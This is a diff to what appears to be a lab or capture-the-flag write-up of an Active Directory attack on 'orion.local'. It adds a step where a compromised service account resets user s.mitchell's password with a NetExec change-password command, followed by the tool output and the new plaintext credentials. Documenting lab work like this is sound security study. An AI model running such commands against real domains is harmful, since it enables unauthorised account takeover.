@@ -217,6 +217,30 @@ PASS=password2510
 svc-onboarding -> s.mitchell -> d.miller
 ```
 
+#### Change s.mitchell password
+
+```
+nxc smb "$IP" -u "$USER" -p "$PASS" -M change-password -o USER="$TUSER" NEWPASS=NewPass123!
+/usr/lib/python3/dist-packages/lsassy/impacketfile.py:90: SyntaxWarning: 'return' in a 'finally' block
+  return True
+SMB         10.0.0.5        445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domain:orion.local) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB         10.0.0.5        445    DC01             [+] orion.local\svc-onboarding:password2510 
+SMB         10.0.0.5        445    DC01             [-] Provided Neo4J credentials (neo4j:bloodhoundcommunityedition) are not valid.
+CHANGE-P... 10.0.0.5        445    DC01             [+] Successfully changed password for s.mitchell
+
+```
+
+```
+DOMAIN=orion.local
+IP=10.0.0.5
+USER=s.mitchell
+PASS=NewPass123!
+```
+
+
+#### 
+
+
 
 ## Initial Access 
 
